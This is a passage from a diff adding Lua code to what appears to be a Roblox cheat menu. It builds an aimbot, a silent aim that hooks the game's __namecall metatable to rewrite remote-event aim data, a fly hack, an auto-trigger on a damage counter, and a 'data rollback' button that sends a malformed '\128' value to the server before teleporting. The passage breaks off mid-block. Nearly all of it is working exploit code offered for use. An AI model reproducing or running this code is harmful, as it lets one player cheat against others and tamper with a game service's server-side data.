+                            ClosestPlayer = Character.HumanoidRootPart
+                            ClosestDistance = Distance
+                        end
+                    end
+                end
+            end
+        end
+
+        return ClosestPlayer
+    end
+
+    trackConnection(aimBindBtn.MouseButton1Click:Connect(function()
+        bindingAim = true
+        aimBindBtn.Text = "Press key..."
+    end))
+
+    trackConnection(aimModeBtn.MouseButton1Click:Connect(function()
+        aimBindMode = (aimBindMode == "Toggle") and "Hold" or "Toggle"
+        aimModeBtn.Text = "Mode: " .. aimBindMode
+    end))
+
+    trackConnection(predBox.FocusLost:Connect(function()
+        local v = tonumber(predBox.Text)
+        if v then
+            aimPrediction = math.clamp(v, 0, 1)
+            predBox.Text = tostring(aimPrediction)
+        else
+            predBox.Text = tostring(aimPrediction)
+        end
+    end))
+
+    trackConnection(fovBox.FocusLost:Connect(function()
+        local v = tonumber(fovBox.Text)
+        if v then
+            fovRadius = math.clamp(v, 50, 2000)
+            fovBox.Text = tostring(fovRadius)
+        else
+            fovBox.Text = tostring(fovRadius)
+        end
+    end))
+
+    trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+        if not isUnlocked then return end
+        if bindingAim then
+            local bindType = input.UserInputType
+            if bindType == Enum.UserInputType.Keyboard then
+                aimBind = input.KeyCode
+            else
+                aimBind = bindType
+            end
+            aimBindBtn.Text = "Bind: " .. tostring(aimBind.Name):gsub("MouseButton", "MB")
+            bindingAim = false
+            return
+        end
+        if gp or not aimBind then return end
+        
+        local isPressed = (input.KeyCode == aimBind or input.UserInputType == aimBind)
+        if isPressed then
+            if aimBindMode == "Toggle" then
+                aimEnabled = not aimEnabled
+                if aimEnabled then
+                    currentTarget = FindNearestEnemy()
+                else
+                    currentTarget = nil
+                end
+            else
+                aimEnabled = true
+                currentTarget = FindNearestEnemy()
+            end
+            statusLabel.Text = aimEnabled and "● ON" or "● OFF"
+            statusLabel.TextColor3 = aimEnabled and Color3.fromRGB(34, 197, 94) or Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    trackConnection(UserInputService.InputEnded:Connect(function(input)
+        if not aimBind or aimBindMode == "Toggle" then return end
+        if input.KeyCode == aimBind or input.UserInputType == aimBind then
+            aimEnabled = false
+            currentTarget = nil
+            statusLabel.Text = "● OFF"
+            statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    trackConnection(RunService.Heartbeat:Connect(function()
+        if not isUnlocked then return end
+        
+        if aimEnabled then
+            if not currentTarget or not currentTarget.Parent then
+                currentTarget = FindNearestEnemy()
+            end
+            
+            if currentTarget then
+                local camera = workspace.CurrentCamera
+                local targetPosition = currentTarget.Position + currentTarget.Velocity * aimPrediction
+                
+                camera.CFrame = CFrame.new(camera.CFrame.Position, targetPosition)
+            end
+        else
+            currentTarget = nil
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            aimEnabled = false
+            currentTarget = nil
+            bindingAim = false
+            _G.karmazynAimbot = nil
+        end)
+    end
+
+    _G.karmazynAimbot = {
+        Enabled = function() return aimEnabled end,
+        Prediction = function() return aimPrediction end,
+        FOV = function() return fovRadius end,
+    }
+end
+
+do
+    local silentEnabled = false
+    local silentBind = nil
+    local silentMode = "Toggle"
+    local silentFovRadius = 500
+    local silentPrediction = 0.187
+    local silentAimPart = "HumanoidRootPart"
+    local silentCachedTarget = nil
+    local silentCachedCFrame = nil
+    local bindingSilent = false
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 400, 0, 180)
+    win.Position = UDim2.new(0, 345, 0, 200)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "SILENT AIM (INFINITE)"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 12
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local sBindBtn = Instance.new("TextButton", content)
+    sBindBtn.Size = UDim2.new(0, 170, 0, 28)
+    sBindBtn.Position = UDim2.new(0, 0, 0, y)
+    sBindBtn.Text = "BIND: NONE"
+    sBindBtn.Font = Enum.Font.GothamSemibold
+    sBindBtn.TextSize = 11
+    sBindBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    sBindBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", sBindBtn).CornerRadius = UDim.new(0, 6)
+
+    local sModeBtn = Instance.new("TextButton", content)
+    sModeBtn.Size = UDim2.new(0, 170, 0, 28)
+    sModeBtn.Position = UDim2.new(0, 180, 0, y)
+    sModeBtn.Text = "Mode: Toggle"
+    sModeBtn.Font = Enum.Font.GothamSemibold
+    sModeBtn.TextSize = 12
+    sModeBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    sModeBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", sModeBtn).CornerRadius = UDim.new(0, 6)
+    y += 36
+
+    local predLabel = Instance.new("TextLabel", content)
+    predLabel.Size = UDim2.new(0, 170, 0, 22)
+    predLabel.Position = UDim2.new(0, 0, 0, y)
+    predLabel.Text = "Prediction:"
+    predLabel.Font = Enum.Font.Gotham
+    predLabel.TextSize = 12
+    predLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    predLabel.BackgroundTransparency = 1
+    predLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local predBox = Instance.new("TextBox", content)
+    predBox.Size = UDim2.new(0, 170, 0, 28)
+    predBox.Position = UDim2.new(0, 180, 0, y)
+    predBox.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+    predBox.TextColor3 = Color3.new(1, 1, 1)
+    predBox.Font = Enum.Font.Code
+    predBox.TextSize = 12
+    predBox.PlaceholderText = "0.187"
+    predBox.Text = "0.187"
+    Instance.new("UICorner", predBox).CornerRadius = UDim.new(0, 5)
+    y += 32
+
+    local fovLabel = Instance.new("TextLabel", content)
+    fovLabel.Size = UDim2.new(0, 170, 0, 22)
+    fovLabel.Position = UDim2.new(0, 0, 0, y)
+    fovLabel.Text = "FOV Radius:"
+    fovLabel.Font = Enum.Font.Gotham
+    fovLabel.TextSize = 12
+    fovLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    fovLabel.BackgroundTransparency = 1
+    fovLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local fovBox = Instance.new("TextBox", content)
+    fovBox.Size = UDim2.new(0, 170, 0, 28)
+    fovBox.Position = UDim2.new(0, 180, 0, y)
+    fovBox.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+    fovBox.TextColor3 = Color3.new(1, 1, 1)
+    fovBox.Font = Enum.Font.Code
+    fovBox.TextSize = 12
+    fovBox.PlaceholderText = "500"
+    fovBox.Text = "500"
+    Instance.new("UICorner", fovBox).CornerRadius = UDim.new(0, 5)
+    y += 36
+
+    local statusLabel = Instance.new("TextLabel", content)
+    statusLabel.Size = UDim2.new(1, 0, 0, 30)
+    statusLabel.Position = UDim2.new(0, 0, 0, y)
+    statusLabel.Text = "● OFF"
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextSize = 14
+    statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Center
+
+    trackConnection(sBindBtn.MouseButton1Click:Connect(function()
+        bindingSilent = true
+        sBindBtn.Text = "Press key..."
+    end))
+
+    trackConnection(sModeBtn.MouseButton1Click:Connect(function()
+        silentMode = (silentMode == "Toggle") and "Hold" or "Toggle"
+        sModeBtn.Text = "Mode: " .. silentMode
+    end))
+
+    trackConnection(predBox.FocusLost:Connect(function()
+        local v = tonumber(predBox.Text)
+        if v then
+            silentPrediction = math.clamp(v, 0, 1)
+            predBox.Text = tostring(silentPrediction)
+        else
+            predBox.Text = tostring(silentPrediction)
+        end
+    end))
+
+    trackConnection(fovBox.FocusLost:Connect(function()
+        local v = tonumber(fovBox.Text)
+        if v then
+            silentFovRadius = math.clamp(v, 1, 999999)
+            fovBox.Text = tostring(silentFovRadius)
+        else
+            fovBox.Text = tostring(silentFovRadius)
+        end
+    end))
+
+    trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+        if not isUnlocked then return end
+        if bindingSilent then
+            local bindType = input.UserInputType
+            if bindType == Enum.UserInputType.Keyboard then
+                silentBind = input.KeyCode
+            else
+                silentBind = bindType
+            end
+            sBindBtn.Text = "Bind: " .. tostring(silentBind.Name):gsub("MouseButton", "MB")
+            bindingSilent = false
+            return
+        end
+        
+        if gp or not silentBind then return end
+        
+        local isPressed = (input.KeyCode == silentBind or input.UserInputType == silentBind)
+        if isPressed then
+            if silentMode == "Toggle" then
+                silentEnabled = not silentEnabled
+            else
+                silentEnabled = true
+            end
+            statusLabel.Text = silentEnabled and "● ON" or "● OFF"
+            statusLabel.TextColor3 = silentEnabled and Color3.fromRGB(34, 197, 94) or Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    trackConnection(UserInputService.InputEnded:Connect(function(input)
+        if not silentBind or silentMode == "Toggle" then return end
+        if input.KeyCode == silentBind or input.UserInputType == silentBind then
+            silentEnabled = false
+            statusLabel.Text = "● OFF"
+            statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    trackConnection(RunService.Heartbeat:Connect(function()
+        if not isUnlocked then return end
+
+        silentCachedTarget = nil
+        silentCachedCFrame = nil
+        if not silentEnabled then return end
+
+        local best = nil
+        local dist = silentFovRadius
+        local cam = workspace.CurrentCamera
+        local MousePos = cam.ViewportSize / 2
+
+        for _, p in pairs(Players:GetPlayers()) do
+            if p == lp then continue end
+            local char = p.Character
+            if not char then continue end
+            local part = char:FindFirstChild(silentAimPart)
+            local hum = char:FindFirstChildOfClass("Humanoid")
+            if not part or not hum or hum.Health <= 0 then continue end
+            if not part.Parent then continue end
+
+            local pos, vis = cam:WorldToViewportPoint(part.Position)
+            if not vis then continue end
+
+            local d = (Vector2.new(pos.X, pos.Y) - MousePos).Magnitude
+            if d < dist then
+                best = part
+                dist = d
+            end
+        end
+
+        silentCachedTarget = best
+
+        if silentCachedTarget and silentCachedTarget.Parent then
+            local targetPos = silentCachedTarget.Position + (silentCachedTarget.Velocity * silentPrediction)
+            local camPos = cam.CFrame.Position
+            silentCachedCFrame = CFrame.new(targetPos, targetPos + (targetPos - camPos).Unit)
+        end
+    end))
+
+    if supportsHook then
+        local mt = getrawmetatable(game)
+        local oldNamecall = mt.__namecall
+        setreadonly(mt, false)
+        mt.__namecall = newcclosure(function(self, ...)
+            local method = getnamecallmethod()
+            local args = {...}
+            if method == "FireServer" and self.Name == "update" then
+                if args[1] == "fixmouse" and silentEnabled and silentCachedCFrame then
+                    args[2] = silentCachedCFrame
+                    return oldNamecall(self, table.unpack(args))
+                end
+            end
+            return oldNamecall(self, ...)
+        end)
+        setreadonly(mt, true)
+    else
+        silentEnabled = false
+        task.defer(function()
+            sBindBtn.Text = "No support"
+            sBindBtn.BackgroundColor3 = Color3.fromRGB(80, 30, 30)
+            sBindBtn.AutoButtonColor = false
+            sModeBtn.Text = "N/A"
+            sModeBtn.BackgroundColor3 = Color3.fromRGB(50, 50, 55)
+            sModeBtn.AutoButtonColor = false
+        end)
+    end
+
+    if registerCleanup then
+        registerCleanup(function()
+            silentEnabled = false
+            silentCachedTarget = nil
+            silentCachedCFrame = nil
+            bindingSilent = false
+            _G.karmazynSilentAim = nil
+        end)
+    end
+
+    _G.karmazynSilentAim = {
+        Enabled = function() return silentEnabled end,
+        Prediction = function() return silentPrediction end,
+        FOV = function() return silentFovRadius end,
+    }
+end
+
+do
+    local flyEnabled = false
+    local flyBind = Enum.KeyCode.P
+    local flyMode = "Toggle"
+    local flySpeed = 300
+    local bindingFly = false
+    local flyLoop = nil
+    local flyGyro = nil
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 320, 0, 160)
+    win.Position = UDim2.new(0, 15, 0, 320)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "FLY"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local flyBindBtn = Instance.new("TextButton", content)
+    flyBindBtn.Size = UDim2.new(0, 130, 0, 28)
+    flyBindBtn.Position = UDim2.new(0, 0, 0, y)
+    flyBindBtn.Text = "BIND: P"
+    flyBindBtn.Font = Enum.Font.GothamSemibold
+    flyBindBtn.TextSize = 12
+    flyBindBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    flyBindBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", flyBindBtn).CornerRadius = UDim.new(0, 6)
+
+    local flyModeBtn = Instance.new("TextButton", content)
+    flyModeBtn.Size = UDim2.new(0, 130, 0, 28)
+    flyModeBtn.Position = UDim2.new(0, 140, 0, y)
+    flyModeBtn.Text = "Mode: Toggle"
+    flyModeBtn.Font = Enum.Font.GothamSemibold
+    flyModeBtn.TextSize = 12
+    flyModeBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    flyModeBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", flyModeBtn).CornerRadius = UDim.new(0, 6)
+    y += 36
+
+    local flySpeedLbl = Instance.new("TextLabel", content)
+    flySpeedLbl.Size = UDim2.new(1, 0, 0, 22)
+    flySpeedLbl.Position = UDim2.new(0, 0, 0, y)
+    flySpeedLbl.Text = "Fly Speed: " .. flySpeed
+    flySpeedLbl.Font = Enum.Font.Gotham
+    flySpeedLbl.TextSize = 12
+    flySpeedLbl.TextColor3 = Color3.fromRGB(180, 180, 190)
+    flySpeedLbl.BackgroundTransparency = 1
+    flySpeedLbl.TextXAlignment = Enum.TextXAlignment.Left
+    y += 26
+
+    local flySliderTrack = Instance.new("TextButton", content)
+    flySliderTrack.Size = UDim2.new(1, 0, 0, 8)
+    flySliderTrack.Position = UDim2.new(0, 0, 0, y)
+    flySliderTrack.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+    flySliderTrack.Text = ""
+    flySliderTrack.AutoButtonColor = false
+    Instance.new("UICorner", flySliderTrack).CornerRadius = UDim.new(1, 0)
+    local fstStroke = Instance.new("UIStroke", flySliderTrack)
+    fstStroke.Color = Color3.fromRGB(50, 50, 55)
+    fstStroke.Thickness = 1
+
+    local flySliderFill = Instance.new("Frame", flySliderTrack)
+    flySliderFill.Size = UDim2.new(flySpeed/2000, 0, 1, 0)
+    flySliderFill.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+    flySliderFill.BorderSizePixel = 0
+    Instance.new("UICorner", flySliderFill).CornerRadius = UDim.new(1, 0)
+    y += 16
+
+    local statusLabel = Instance.new("TextLabel", content)
+    statusLabel.Size = UDim2.new(1, 0, 0, 30)
+    statusLabel.Position = UDim2.new(0, 0, 0, y)
+    statusLabel.Text = "● OFF"
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextSize = 14
+    statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Center
+
+    trackConnection(flyBindBtn.MouseButton1Click:Connect(function()
+        bindingFly = true
+        flyBindBtn.Text = "Press key..."
+    end))
+
+    trackConnection(flyModeBtn.MouseButton1Click:Connect(function()
+        flyMode = (flyMode == "Toggle") and "Hold" or "Toggle"
+        flyModeBtn.Text = "Mode: " .. flyMode
+    end))
+
+    local draggingSlider = false
+    local function updateFlySlider(input)
+        local pct = math.clamp((input.Position.X - flySliderTrack.AbsolutePosition.X) / flySliderTrack.AbsoluteSize.X, 0, 1)
+        flySpeed = math.floor(1 + (pct * 1999))
+        flySliderFill.Size = UDim2.new(pct, 0, 1, 0)
+        flySpeedLbl.Text = "Fly Speed: " .. flySpeed
+    end
+
+    trackConnection(flySliderTrack.InputBegan:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            draggingSlider = true
+            updateFlySlider(input)
+        end
+    end))
+
+    trackConnection(UserInputService.InputChanged:Connect(function(input)
+        if draggingSlider and input.UserInputType == Enum.UserInputType.MouseMovement then
+            updateFlySlider(input)
+        end
+    end))
+
+    trackConnection(UserInputService.InputEnded:Connect(function(input)
+        if input.UserInputType == Enum.UserInputType.MouseButton1 then
+            draggingSlider = false
+        end
+    end))
+
+    local function setFlyState(state)
+        local char = lp.Character
+        local hrp = char and char:FindFirstChild("HumanoidRootPart")
+        local hum = char and char:FindFirstChildWhichIsA("Humanoid")
+        if not hrp or not hum then return end
+
+        if state then
+            flyEnabled = true
+            
+            if flyGyro then flyGyro:Destroy() end
+            flyGyro = Instance.new("BodyGyro", hrp)
+            flyGyro.P = 9e4
+            flyGyro.MaxTorque = Vector3.new(9e9, 9e9, 9e9)
+            flyGyro.CFrame = hrp.CFrame
+            
+            hum.PlatformStand = true
+
+            if flyLoop then flyLoop:Disconnect() end
+            flyLoop = trackConnection(RunService.PreSimulation:Connect(function()
+                local cam = workspace.CurrentCamera
+                if not cam or not hrp then return end
+                
+                local moveDir = Vector3.new()
+                if UserInputService:IsKeyDown(Enum.KeyCode.W) then moveDir = moveDir + cam.CFrame.LookVector end
+                if UserInputService:IsKeyDown(Enum.KeyCode.S) then moveDir = moveDir - cam.CFrame.LookVector end
+                if UserInputService:IsKeyDown(Enum.KeyCode.A) then moveDir = moveDir - cam.CFrame.RightVector end
+                if UserInputService:IsKeyDown(Enum.KeyCode.D) then moveDir = moveDir + cam.CFrame.RightVector end
+                if UserInputService:IsKeyDown(Enum.KeyCode.Space) then moveDir = moveDir + Vector3.new(0, 1, 0) end
+                if UserInputService:IsKeyDown(Enum.KeyCode.LeftShift) then moveDir = moveDir - Vector3.new(0, 1, 0) end
+                
+                if moveDir.Magnitude > 0 then 
+                    moveDir = moveDir.Unit 
+                end
+                
+                hrp.AssemblyLinearVelocity = moveDir * (flySpeed * 5)
+                flyGyro.CFrame = cam.CFrame
+            end))
+        else
+            flyEnabled = false
+            if flyGyro then flyGyro:Destroy(); flyGyro = nil end
+            if hum then hum.PlatformStand = false end
+            if hrp then hrp.AssemblyLinearVelocity = Vector3.new(0,0,0) end
+            if flyLoop then flyLoop:Disconnect(); flyLoop = nil end
+        end
+    end
+
+    trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+        if not isUnlocked then return end
+        if bindingFly then
+            local bindType = input.UserInputType
+            if bindType == Enum.UserInputType.Keyboard then
+                flyBind = input.KeyCode
+            else
+                flyBind = bindType
+            end
+            flyBindBtn.Text = "Bind: " .. tostring(flyBind.Name):gsub("MouseButton", "MB")
+            bindingFly = false
+            return
+        end
+
+        if gp or not flyBind then return end
+        if input.KeyCode == flyBind or input.UserInputType == flyBind then
+            if flyMode == "Toggle" then
+                setFlyState(not flyEnabled)
+            elseif flyMode == "Hold" then
+                setFlyState(true)
+            end
+            statusLabel.Text = flyEnabled and "● ON" or "● OFF"
+            statusLabel.TextColor3 = flyEnabled and Color3.fromRGB(34, 197, 94) or Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    trackConnection(UserInputService.InputEnded:Connect(function(input)
+        if not flyBind or flyMode == "Toggle" then return end
+        if input.KeyCode == flyBind or input.UserInputType == flyBind then
+            setFlyState(false)
+            statusLabel.Text = "● OFF"
+            statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            setFlyState(false)
+            flyEnabled = false
+            bindingFly = false
+            if flyGyro then flyGyro:Destroy(); flyGyro = nil end
+            if flyLoop then flyLoop:Disconnect(); flyLoop = nil end
+            _G.karmazynFly = nil
+        end)
+    end
+
+    _G.karmazynFly = {
+        Enabled = function() return flyEnabled end,
+        Speed = function() return flySpeed end,
+    }
+end
+
+do
+    local autoPBEnabled = false
+    local damageThreshold = 200000
+    local hasTriggered = false
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 320, 0, 100)
+    win.Position = UDim2.new(0, 15, 0, 490)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "AUTO PB"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local toggleBtn = Instance.new("TextButton", content)
+    toggleBtn.Size = UDim2.new(1, 0, 0, 32)
+    toggleBtn.Position = UDim2.new(0, 0, 0, 8)
+    toggleBtn.Text = "AUTO PB: OFF"
+    toggleBtn.Font = Enum.Font.GothamBold
+    toggleBtn.TextSize = 13
+    toggleBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+    toggleBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", toggleBtn).CornerRadius = UDim.new(0, 6)
+
+    local function getDamageCounter()
+        local char = workspace:FindFirstChild(lp.Name)
+        if char then
+            local combat = char:FindFirstChild("combat")
+            if combat then
+                local damageCounter = combat:FindFirstChild("damagecounter")
+                if damageCounter then
+                    local success, val = pcall(function() return damageCounter.Value end)
+                    if success and val ~= nil then
+                        return tonumber(val) or 0
+                    end
+                end
+            end
+        end
+        return 0
+    end
+
+    local function clickBothButtonsOnce()
+        pcall(function()
+            local vim = game:GetService("VirtualInputManager")
+            vim:SendMouseButtonEvent(0, 0, 1, true, game, 0)
+            vim:SendMouseButtonEvent(0, 0, 0, true, game, 0)
+            task.wait(0.05)
+            vim:SendMouseButtonEvent(0, 0, 0, false, game, 0)
+            vim:SendMouseButtonEvent(0, 0, 1, false, game, 0)
+        end)
+    end
+
+    trackConnection(toggleBtn.MouseButton1Click:Connect(function()
+        autoPBEnabled = not autoPBEnabled
+        hasTriggered = false
+        toggleBtn.Text = "AUTO PB: " .. (autoPBEnabled and "ON" or "OFF")
+        toggleBtn.BackgroundColor3 = autoPBEnabled and Color3.fromRGB(0, 150, 60) or Color3.fromRGB(180, 40, 40)
+    end))
+
+    trackConnection(RunService.Heartbeat:Connect(function()
+        if not isUnlocked or not autoPBEnabled or hasTriggered then return end
+
+        local damageValue = getDamageCounter()
+        
+        if damageValue >= damageThreshold then
+            hasTriggered = true
+            clickBothButtonsOnce()
+            
+            toggleBtn.Text = "AUTO PB: TRIGGERED!"
+            toggleBtn.BackgroundColor3 = Color3.fromRGB(255, 150, 0)
+            task.wait(1)
+            if autoPBEnabled then
+                toggleBtn.Text = "AUTO PB: ON"
+                toggleBtn.BackgroundColor3 = Color3.fromRGB(0, 150, 60)
+            end
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            autoPBEnabled = false
+            hasTriggered = false
+            _G.karmazynAutoPB = nil
+        end)
+    end
+
+    _G.karmazynAutoPB = {
+        Enabled = function() return autoPBEnabled end,
+        Threshold = function() return damageThreshold end,
+        Reset = function() hasTriggered = false end,
+    }
+end
+
+do
+    local TeleportService = game:GetService("TeleportService")
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 400, 0, 100)
+    win.Position = UDim2.new(0, 345, 0, 388)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "DATA ROLLBACK"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 12
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local rollbackBtn = Instance.new("TextButton", content)
+    rollbackBtn.Size = UDim2.new(1, 0, 0, 32)
+    rollbackBtn.Position = UDim2.new(0, 0, 0, 8)
+    rollbackBtn.Text = "🔄 Rollback Data"
+    rollbackBtn.Font = Enum.Font.GothamBold
+    rollbackBtn.TextSize = 13
+    rollbackBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+    rollbackBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", rollbackBtn).CornerRadius = UDim.new(0, 6)
+
+    local confirmRollback = false
+
+    trackConnection(rollbackBtn.MouseButton1Click:Connect(function()
+        if not confirmRollback then
+            confirmRollback = true
+            rollbackBtn.Text = "⚠️ Click Again to Confirm"
+            rollbackBtn.BackgroundColor3 = Color3.fromRGB(255, 100, 0)
+            task.delay(3, function()
+                if confirmRollback then
+                    confirmRollback = false
+                    rollbackBtn.Text = "🔄 Rollback Data"
+                    rollbackBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+                end
+            end)
+        else
+            rollbackBtn.Text = "Rolling back..."
+            rollbackBtn.BackgroundColor3 = Color3.fromRGB(255, 150, 0)
+            rollbackBtn.AutoButtonColor = false
+            
+            pcall(function()
+                event:FireServer("band", "\128")
+            end)
+            
+            task.wait(0.5)
+            pcall(function()
+                TeleportService:Teleport(game.PlaceId, player)
+            end)
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            confirmRollback = false
+            _G.karmazynRollback = nil
+        end)
+    end
+
+    _G.karmazynRollback = {
+        Rollback = function()
+            pcall(function()
+                event:FireServer("band", "\128")
+            end)
+            task.wait(0.5)
+            pcall(function()
+                TeleportService:Teleport(game.PlaceId, player)
+            end)
+        end
+    }
+end
+
+do
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 320, 0, 100)
+    win.Position = UDim2.new(0, 15, 0, 600)
